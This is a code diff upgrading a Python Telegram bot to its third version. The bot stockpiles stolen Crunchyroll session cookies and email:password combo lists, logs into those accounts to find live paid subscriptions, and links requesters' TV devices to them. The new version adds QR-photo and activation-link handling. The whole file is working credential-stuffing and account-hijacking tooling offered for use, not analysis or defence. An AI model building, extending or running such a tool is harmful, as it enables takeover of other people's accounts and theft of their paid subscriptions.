@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 """
-HawkinsCrunchyroll_bot v2 — Fixed TV Device Linking + Cookie & Email:Pass ZIP Support + Debugger
+HawkinsCrunchyroll_bot v3 — Zero-Scan Upload Animation + QR Code/Image TV Login + On-Demand Scanner
 """
 
 import os
@@ -9,10 +9,12 @@ import io
 import sys
 import json
 import uuid
+import time
 import base64
 import shutil
 import hashlib
 import zipfile
+import asyncio
 import logging
 import threading
 from pathlib import Path
@@ -58,7 +60,6 @@ logging.basicConfig(
         logging.FileHandler(LOG_FILE, encoding="utf-8"),
     ],
 )
-# Silence noisy telegram polling debug logs so only Crunchyroll logs stay clear
 logging.getLogger("httpx").setLevel(logging.WARNING)
 logging.getLogger("telegram").setLevel(logging.WARNING)
 log = logging.getLogger("HawkinsCrunchyBot")
@@ -83,7 +84,7 @@ SESSION.mount("https://", ADAPTER)
 
 
 # ==============================================================================
-# 2. SMART PARSER & ZERO-SCAN UPLOAD (COOKIES + EMAIL:PASS IN ZIP/TXT)
+# 2. SMART PARSER (COOKIES & EMAIL:PASS)
 # ==============================================================================
 def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
     cookies = {}
@@ -145,13 +146,11 @@ def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
 
 
 def extract_combos_from_text(content: str) -> list:
-    """Extract email:password pairs from text content."""
     combos = []
     for line in content.splitlines():
         line = line.strip()
         if not line or line.startswith("#") or "\t" in line:
             continue
-        # Remove trailing metadata like " | Plan: Mega Fan"
         clean_part = line.split("|")[0].strip()
         if re.match(r'^[\w\.-]+@[\w\.-]+\.\w+:[^\s]+$', clean_part):
             em, _, pw = clean_part.partition(":")
@@ -160,21 +159,21 @@ def extract_combos_from_text(content: str) -> list:
 
 
 def save_uploaded_bytes(filename: str, raw_bytes: bytes) -> Dict[str, int]:
-    """Zero-scan save: Cookies aur Email:Pass dono ko ZIP/TXT se extract karke save karta hai."""
+    """Zero-Scan Save: Bina API check kiye cookies aur email:pass save karta hai."""
     saved_cookies = 0
     saved_combos = 0
     skipped = 0
     valid_exts = (".txt", ".lce", ".json")
 
+    existing_names = {
+        p.name for p in list(SAVED_POOL_DIR.glob("*.txt")) + list(WORKING_POOL_DIR.glob("*.txt"))
+    }
+
     def _is_duplicate(tag: str) -> bool:
-        for existing in list(SAVED_POOL_DIR.glob("*.txt")) + list(WORKING_POOL_DIR.glob("*.txt")):
-            if tag in existing.name:
-                return True
-        return False
+        return any(tag in name for name in existing_names)
 
     def _store_text_blob(name: str, raw_text: str):
         nonlocal saved_cookies, saved_combos, skipped
-        # 1. Check if it contains cookie (etp_rt)
         parsed = parse_cookies_smart(raw_text, name)
         etp = parsed.get("etp_rt")
         if etp:
@@ -183,12 +182,12 @@ def save_uploaded_bytes(filename: str, raw_bytes: bytes) -> Dict[str, int]:
                 skipped += 1
                 return
             clean_name = re.sub(r'[<>:"/\\|?*\x00-\x1f]', "_", Path(name).stem)
-            dest = SAVED_POOL_DIR / f"ck_{clean_name}_{short_id}.txt"
-            dest.write_text(raw_text, encoding="utf-8")
+            out_name = f"ck_{clean_name}_{short_id}.txt"
+            (SAVED_POOL_DIR / out_name).write_text(raw_text, encoding="utf-8")
+            existing_names.add(out_name)
             saved_cookies += 1
             return
 
-        # 2. Check if it contains email:password combos
         combos = extract_combos_from_text(raw_text)
         if combos:
             for em, pw in combos:
@@ -197,8 +196,9 @@ def save_uploaded_bytes(filename: str, raw_bytes: bytes) -> Dict[str, int]:
                     skipped += 1
                     continue
                 safe_em = re.sub(r'[^a-zA-Z0-9]', '_', em.split("@")[0])
-                dest = SAVED_POOL_DIR / f"acc_{safe_em}_{tag}.txt"
-                dest.write_text(f"{em}:{pw}", encoding="utf-8")
+                out_name = f"acc_{safe_em}_{tag}.txt"
+                (SAVED_POOL_DIR / out_name).write_text(f"{em}:{pw}", encoding="utf-8")
+                existing_names.add(out_name)
                 saved_combos += 1
             return
 
@@ -224,7 +224,7 @@ def save_uploaded_bytes(filename: str, raw_bytes: bytes) -> Dict[str, int]:
 
 
 # ==============================================================================
-# 3. LIVE ACCOUNT VERIFICATION (COOKIE & EMAIL:PASS)
+# 3. ON-DEMAND LIVE CHECKER (Runs ONLY when user triggers /tv or /scan)
 # ==============================================================================
 def verify_subscription_with_token(access_token: str, account_id: str, ua: str) -> Tuple[bool, Optional[Dict], str]:
     auth_headers = {"Authorization": f"Bearer {access_token}", "User-Agent": ua, "Accept": "application/json"}
@@ -236,7 +236,6 @@ def verify_subscription_with_token(access_token: str, account_id: str, ua: str) 
     email = me.get("email", "unknown")
     ext_id = me.get("external_id", "")
 
-    # Primary v4 subscription
     r_sub = SESSION.get(SUBS_V4_URL.format(account_id=account_id), headers=auth_headers, timeout=12)
     if r_sub.status_code == 200:
         subs = r_sub.json().get("subscriptions") or []
@@ -250,7 +249,6 @@ def verify_subscription_with_token(access_token: str, account_id: str, ua: str) 
                 plan_name = tier.get("text") or tier.get("value") or "Premium"
                 return True, {"email": email, "plan": plan_name, "expiry": expiry}, "VALID_V4"
 
-    # Third-party channel subscription
     if ext_id:
         r_3p = SESSION.get(SUBS_3P_URL.format(external_id=ext_id), headers=auth_headers, timeout=10)
         if r_3p.status_code == 200:
@@ -266,12 +264,11 @@ def verify_subscription_with_token(access_token: str, account_id: str, ua: str) 
 
 
 def check_pool_item_live(file_path: Path) -> Tuple[bool, Optional[Dict], str]:
-    """Cookie file ya Email:Pass file dono ko check karke active session + cookies return karta hai."""
     filename = file_path.name
     content = file_path.read_text(encoding="utf-8", errors="ignore").strip()
     ua = "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0"
 
-    # Case A: Email:Password file
+    # Case A: Email:Password
     if filename.startswith("acc_") or (":" in content and "etp_rt" not in content and "\t" not in content):
         em, _, pw = content.split("|")[0].strip().partition(":")
         dev_id = str(uuid.uuid4())
@@ -319,19 +316,17 @@ def check_pool_item_live(file_path: Path) -> Tuple[bool, Optional[Dict], str]:
             if not ok:
                 return False, None, rsn
 
-            # Extract session cookies from scraper jar for TV linking
-            jar_dict = scraper.cookies.get_dict()
             sub_info.update({
                 "access_token": access_token,
                 "device_id": dev_id,
-                "cookies": jar_dict,
+                "cookies": scraper.cookies.get_dict(),
                 "type": "Email:Pass",
             })
             return True, sub_info, rsn
         except Exception as e:
             return False, None, f"COMBO_ERR: {str(e)[:40]}"
 
-    # Case B: Cookie file
+    # Case B: Cookie
     jar = parse_cookies_smart(content, filename)
     etp = jar.get("etp_rt")
     if not etp:
@@ -379,7 +374,7 @@ def check_pool_item_live(file_path: Path) -> Tuple[bool, Optional[Dict], str]:
 
 
 # ==============================================================================
-# 4. FIXED TV DEVICE ACTIVATOR (Supports Raw Code & Full QR URL)
+# 4. QR CODE DECODER & TV ACTIVATOR
 # ==============================================================================
 def extract_tv_code(raw_input: str) -> str:
     raw_input = raw_input.strip()
@@ -392,19 +387,32 @@ def extract_tv_code(raw_input: str) -> str:
     return re.sub(r'[^A-Z0-9]', '', raw_input.upper())
 
 
+def decode_qr_from_image_bytes(img_bytes: bytes) -> Optional[str]:
+    """TV screen ki QR photo se URL/Code decode karta hai."""
+    try:
+        resp = SESSION.post(
+            "https://api.qrserver.com/v1/read-qr-code/",
+            files={"file": ("tv_qr.jpg", img_bytes, "image/jpeg")},
+            timeout=12,
+        )
+        if resp.status_code == 200:
+            data = resp.json()
+            qr_text = data[0]["symbol"][0].get("data")
+            if qr_text:
+                log.info(f"[QR-DECODE] Decoded QR text: {qr_text}")
+                return qr_text
+    except Exception as e:
+        log.error(f"[QR-DECODE] Failed: {e}")
+    return None
+
+
 def activate_tv_code(acc_info: Dict, raw_code_input: str) -> Tuple[bool, Dict]:
     clean_code = extract_tv_code(raw_code_input)
     anon_id = acc_info.get("device_id") or str(uuid.uuid4())
     access_token = acc_info["access_token"]
     cookies = acc_info.get("cookies") or {}
 
-    debug_info = {
-        "code": clean_code,
-        "anon_id": anon_id,
-        "attempts": [],
-        "error": None,
-    }
-
+    debug_info = {"code": clean_code, "anon_id": anon_id, "attempts": [], "error": None}
     if len(clean_code) < 5:
         debug_info["error"] = "Invalid TV code length"
         return False, debug_info
@@ -420,36 +428,22 @@ def activate_tv_code(acc_info: Dict, raw_code_input: str) -> Tuple[bool, Dict]:
         "ETP-Anonymous-Id": anon_id,
     }
 
-    # Try beta-api first (real device linking endpoint), then www fallback
     for url in TV_ENDPOINTS:
         try:
-            resp = SESSION.post(
-                url,
-                headers=headers,
-                cookies=cookies,
-                json={"user_code": clean_code},
-                timeout=15,
-            )
+            resp = SESSION.post(url, headers=headers, cookies=cookies, json={"user_code": clean_code}, timeout=15)
             body_preview = resp.text[:300]
             log.info(f"[TV-DEBUG] POST {url} | Code: {clean_code} | HTTP {resp.status_code} | Body: {body_preview}")
-
-            debug_info["attempts"].append({
-                "url": url,
-                "status": resp.status_code,
-                "body": body_preview,
-            })
+            debug_info["attempts"].append({"url": url, "status": resp.status_code, "body": body_preview})
 
             if resp.status_code in (200, 204):
-                # Check if JSON contains an explicit error field despite 200 OK
                 if '"error"' in body_preview.lower() or '"invalid' in body_preview.lower():
-                    debug_info["error"] = f"Rejected in body: {body_preview}"
+                    debug_info["error"] = f"Rejected: {body_preview}"
                     continue
                 return True, debug_info
 
             debug_info["error"] = f"HTTP {resp.status_code}: {body_preview}"
         except Exception as e:
             debug_info["error"] = str(e)
-            log.error(f"[TV-DEBUG] Exception on {url}: {e}")
 
     return False, debug_info
 
@@ -457,7 +451,6 @@ def activate_tv_code(acc_info: Dict, raw_code_input: str) -> Tuple[bool, Dict]:
 def activate_tv_from_pool(raw_code_input: str) -> Dict:
     pool_files = sorted(WORKING_POOL_DIR.glob("*.txt")) + sorted(SAVED_POOL_DIR.glob("*.txt"))
     clean_code = extract_tv_code(raw_code_input)
-    log.info(f"[TV-POOL] Activating '{clean_code}' | Pool files: {len(pool_files)}")
 
     if not pool_files:
         return {
@@ -472,7 +465,6 @@ def activate_tv_from_pool(raw_code_input: str) -> Dict:
         is_valid, acc_info, reason = check_pool_item_live(fp)
 
         if not is_valid:
-            log.info(f"[TV-POOL] [{scanned}] {fp.name} -> {reason} (Moving to dead_cookies)")
             shutil.move(str(fp), str(DEAD_POOL_DIR / fp.name))
             continue
 
@@ -480,30 +472,26 @@ def activate_tv_from_pool(raw_code_input: str) -> Dict:
             shutil.move(str(fp), str(WORKING_POOL_DIR / fp.name))
 
         tv_ok, tv_debug = activate_tv_code(acc_info, clean_code)
-
         if tv_ok:
-            last_att = tv_debug["attempts"][-1] if tv_debug["attempts"] else {}
             return {
                 "success": True,
                 "message": (
-                    f"🎉 **TV Device Linked!**\n\n"
+                    f"🎉 **TV Activated Successfully!**\n\n"
                     f"📺 **Code:** `{clean_code}`\n"
                     f"📧 **Account:** `{acc_info['email']}` (`{acc_info['type']}`)\n"
                     f"💎 **Plan:** `{acc_info['plan']}` (Exp: `{acc_info['expiry']}`)\n"
-                    f"🔍 **Scanned:** `{scanned}` | **API:** `HTTP {last_att.get('status')}`\n"
-                    f"ℹ️ _TV screen par 'Activate with Code' wale page par rukein, 5 sec mein login ho jayega._"
+                    f"🔍 **Scanned on Demand:** `{scanned}`"
                 ),
                 "debug": tv_debug,
             }
 
-        # Stop immediately if code itself is expired/invalid (400/404)
         if any(a.get("status") in (400, 404) for a in tv_debug.get("attempts", [])):
             return {
                 "success": False,
                 "message": (
-                    f"❌ **TV Code Invalid ya Expire ho gaya hai!**\n\n"
+                    f"❌ **TV Code Invalid ya Expire ho gaya hai!**\n"
                     f"🛠 **Debug:** `{tv_debug.get('error')}`\n"
-                    f"💡 _TV par 'Scan QR Code' aur 'Activate with Code' ke beech switch karne se purana code expire ho jata hai. Naya code bhejein._"
+                    f"💡 _TV screen par QR/Code change mat karein, fresh code bhejein._"
                 ),
                 "debug": tv_debug,
             }
@@ -516,7 +504,7 @@ def activate_tv_from_pool(raw_code_input: str) -> Dict:
 
 
 # ==============================================================================
-# 5. TELEGRAM BOT HANDLERS
+# 5. TELEGRAM BOT HANDLERS (Animation + QR Support + On-Demand Scan)
 # ==============================================================================
 def is_authorized(user_id: int) -> bool:
     return OWNER_ID == 0 or user_id == OWNER_ID
@@ -528,74 +516,51 @@ async def cmd_start(update: Update, context: ContextTypes.DEFAULT_TYPE):
     dead = len(list(DEAD_POOL_DIR.glob("*.txt")))
 
     msg = (
-        "🍿 **Hawkins Crunchyroll TV Bot v2**\n\n"
+        "🍿 **Hawkins Crunchyroll TV Bot v3**\n\n"
         f"📦 **Unchecked Pool:** `{unchecked}`\n"
         f"✅ **Verified Live:** `{working}`\n"
         f"💀 **Dead Moved:** `{dead}`\n\n"
-        "**Features:**\n"
-        "• `.txt` ya `.zip` bhejein (Cookies **ya** `email:pass` dono supported — **Zero-Scan Save**)\n"
-        "• `/tv L8WK4J` ya QR URL bhejein → Live account se TV login karega\n"
-        "• `/tvpass email:pass L8WK4J` → Direct email:pass se TV login\n"
-        "• `/stats` → Pool status dekhein\n"
-        "• `/debug` → Last TV API response dekhein"
+        "**Kaise Use Karein:**\n"
+        "1️⃣ `.zip` ya `.txt` bhejein (Cookies **ya** `email:pass`) → **Zero-Scan Save**\n"
+        "2️⃣ TV login ke liye teeno mein se kuch bhi bhejein:\n"
+        "   • `/tv L8WK4J`\n"
+        "   • Seedha QR URL (`https://www.crunchyroll.com/activate?code=...`)\n"
+        "   • TV ke **QR Code ki Photo** seedha chat mein bhej dein!\n"
+        "3️⃣ `/stats` → Pool count dekhein | `/debug` → Last API log dekhein"
     )
     await update.message.reply_text(msg, parse_mode="Markdown")
 
 
 async def cmd_stats(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    unchecked = len(list(SAVED_POOL_DIR.glob("*.txt")))
+    all_saved = list(SAVED_POOL_DIR.glob("*.txt"))
+    ck_count = sum(1 for f in all_saved if f.name.startswith("ck_"))
+    acc_count = sum(1 for f in all_saved if f.name.startswith("acc_"))
     working = len(list(WORKING_POOL_DIR.glob("*.txt")))
     dead = len(list(DEAD_POOL_DIR.glob("*.txt")))
+
     await update.message.reply_text(
-        f"📊 **Pool Status**\n\n• Unchecked: `{unchecked}`\n• Live Working: `{working}`\n• Dead: `{dead}`",
+        f"📊 **Pool Status (Zero-Scan Storage)**\n\n"
+        f"🍪 **Unchecked Cookies:** `{ck_count}`\n"
+        f"🔑 **Unchecked Email:Pass:** `{acc_count}`\n"
+        f"✅ **Verified Live:** `{working}`\n"
+        f"💀 **Dead:** `{dead}`",
         parse_mode="Markdown",
     )
 
 
 async def cmd_tv(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not context.args:
-        await update.message.reply_text("⚠️ TV Code ya QR URL bhejein! Example: `/tv L8WK4J`", parse_mode="Markdown")
+        await update.message.reply_text("⚠️ TV Code ya QR Link bhejein! Example: `/tv L8WK4J`", parse_mode="Markdown")
         return
 
     raw_code = context.args[0].strip()
     clean_code = extract_tv_code(raw_code)
     status_msg = await update.message.reply_text(
-        f"🔍 Pool scan karke `{clean_code}` link kar raha hoon...",
+        f"🔍 Pool se live account scan karke `{clean_code}` activate kar raha hoon...",
         parse_mode="Markdown",
     )
-
-    result = activate_tv_from_pool(raw_code)
+    result = await asyncio.to_thread(activate_tv_from_pool, raw_code)
     await status_msg.edit_text(result["message"], parse_mode="Markdown")
-
-
-async def cmd_tvpass(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    if len(context.args) < 2 or ":" not in context.args[0]:
-        await update.message.reply_text("⚠️ Format: `/tvpass email@gmail.com:password L8WK4J`", parse_mode="Markdown")
-        return
-
-    em, _, pw = context.args[0].partition(":")
-    raw_code = context.args[1].strip()
-    clean_code = extract_tv_code(raw_code)
-
-    msg = await update.message.reply_text(f"🔐 `{em}` se `{clean_code}` activate kar raha hoon...", parse_mode="Markdown")
-    tmp_file = SAVED_POOL_DIR / f"temp_{uuid.uuid4().hex[:6]}.txt"
-    tmp_file.write_text(f"{em.strip()}:{pw.strip()}", encoding="utf-8")
-
-    ok, acc_info, rsn = check_pool_item_live(tmp_file)
-    tmp_file.unlink(missing_ok=True)
-
-    if not ok:
-        await msg.edit_text(f"❌ Login/Sub Failed: `{rsn}`", parse_mode="Markdown")
-        return
-
-    tv_ok, tv_debug = activate_tv_code(acc_info, clean_code)
-    if tv_ok:
-        await msg.edit_text(
-            f"🎉 **TV Activated!**\n📺 Code: `{clean_code}`\n📧 Account: `{em}` (`{acc_info['plan']}`)",
-            parse_mode="Markdown",
-        )
-    else:
-        await msg.edit_text(f"❌ **TV Activation Failed:** `{tv_debug.get('error')}`", parse_mode="Markdown")
 
 
 async def cmd_debug(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -618,18 +583,80 @@ async def handle_document(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await update.message.reply_text("⚠️ Sirf `.txt`, `.zip`, `.json`, ya `.lce` file bhejein.")
         return
 
-    tg_file = await doc.get_file()
-    raw_bytes = await tg_file.download_as_bytearray()
-    res = save_uploaded_bytes(fname, bytes(raw_bytes))
-
-    await update.message.reply_text(
-        f"📥 **Zero-Scan Upload Complete!**\n\n"
-        f"🍪 **Cookies Saved:** `{res['saved_cookies']}`\n"
-        f"🔑 **Email:Pass Saved:** `{res['saved_combos']}`\n"
-        f"⏭ **Skipped (Duplicate/Empty):** `{res['skipped']}`\n"
-        f"📦 **Total Pool:** `{res['unchecked'] + res['working']}`",
+    # Upload Animation Frames
+    anim_msg = await update.message.reply_text(
+        f"📥 **Uploading `{fname}`...**\n`[██░░░░░░░░] 20%` — Downloading file...",
         parse_mode="Markdown",
     )
+    tg_file = await doc.get_file()
+    raw_bytes = await tg_file.download_as_bytearray()
+
+    await anim_msg.edit_text(
+        f"📦 **Extracting `{fname}`...**\n`[██████░░░░] 60%` — Parsing Cookies & ID:Pass (No API Scan)...",
+        parse_mode="Markdown",
+    )
+    await asyncio.sleep(0.4)
+
+    res = await asyncio.to_thread(save_uploaded_bytes, fname, bytes(raw_bytes))
+
+    await anim_msg.edit_text(
+        f"💾 **Saving to Pool...**\n`[█████████░] 90%` — Finalizing storage...",
+        parse_mode="Markdown",
+    )
+    await asyncio.sleep(0.3)
+
+    total_added = res["saved_cookies"] + res["saved_combos"]
+    total_pool = res["unchecked"] + res["working"]
+
+    await anim_msg.edit_text(
+        f"✅ **Upload Complete! (Zero-Scan)**\n`[██████████] 100%`\n\n"
+        f"🍪 **Cookies Saved:** `{res['saved_cookies']}`\n"
+        f"🔑 **ID:Pass Saved:** `{res['saved_combos']}`\n"
+        f"➕ **Total Added Now:** `{total_added}`\n"
+        f"⏭ **Skipped (Duplicate/Empty):** `{res['skipped']}`\n"
+        f"📦 **Total Pool Ready:** `{total_pool}`\n\n"
+        f"💡 _Scan abhi nahi hua hai — jab aap `/tv` ya QR bhejenge tab live scan hoga._",
+        parse_mode="Markdown",
+    )
+
+
+async def handle_qr_photo(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    """Agar user TV ke QR Code ki photo bheje toh scan karke TV activate karega."""
+    photo = update.message.photo[-1]
+    status_msg = await update.message.reply_text("📷 **QR Code scan kar raha hoon...**", parse_mode="Markdown")
+
+    tg_file = await photo.get_file()
+    img_bytes = await tg_file.download_as_bytearray()
+
+    qr_text = await asyncio.to_thread(decode_qr_from_image_bytes, bytes(img_bytes))
+    if not qr_text:
+        await status_msg.edit_text(
+            "❌ **QR Code read nahi ho paya!**\nPhoto clear aur seedhi kheench kar bhejein, ya `/tv CODE` likhein.",
+            parse_mode="Markdown",
+        )
+        return
+
+    clean_code = extract_tv_code(qr_text)
+    await status_msg.edit_text(
+        f"✅ **QR Detected:** `{clean_code}`\n🔍 Pool se live account scan karke TV activate kar raha hoon...",
+        parse_mode="Markdown",
+    )
+
+    result = await asyncio.to_thread(activate_tv_from_pool, qr_text)
+    await status_msg.edit_text(result["message"], parse_mode="Markdown")
+
+
+async def handle_qr_url_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    """Agar user seedha QR ka link paste kare (https://www.crunchyroll.com/activate?code=...)"""
+    text = (update.message.text or "").strip()
+    if "crunchyroll.com/activate" in text.lower() and "code=" in text.lower():
+        clean_code = extract_tv_code(text)
+        status_msg = await update.message.reply_text(
+            f"🔗 **QR Link Detected:** `{clean_code}`\n🔍 Pool se live account scan karke TV activate kar raha hoon...",
+            parse_mode="Markdown",
+        )
+        result = await asyncio.to_thread(activate_tv_from_pool, text)
+        await status_msg.edit_text(result["message"], parse_mode="Markdown")
 
 
 # ==============================================================================
@@ -640,7 +667,7 @@ web_app = FastAPI()
 
 @web_app.get("/")
 def health():
-    return {"status": "running", "bot": "HawkinsCrunchyroll_bot_v2"}
+    return {"status": "running", "bot": "HawkinsCrunchyroll_bot_v3"}
 
 
 def run_health_server():
@@ -655,15 +682,16 @@ def main():
 
     threading.Thread(target=run_health_server, daemon=True).start()
 
-    log.info("🚀 Starting HawkinsCrunchyroll_bot v2...")
+    log.info("🚀 Starting HawkinsCrunchyroll_bot v3...")
     app = Application.builder().token(BOT_TOKEN).build()
 
     app.add_handler(CommandHandler("start", cmd_start))
     app.add_handler(CommandHandler("stats", cmd_stats))
     app.add_handler(CommandHandler("tv", cmd_tv))
-    app.add_handler(CommandHandler("tvpass", cmd_tvpass))
     app.add_handler(CommandHandler("debug", cmd_debug))
     app.add_handler(MessageHandler(filters.Document.ALL, handle_document))
+    app.add_handler(MessageHandler(filters.PHOTO, handle_qr_photo))
+    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_qr_url_text))
 
     app.run_polling(drop_pending_updates=True)
 
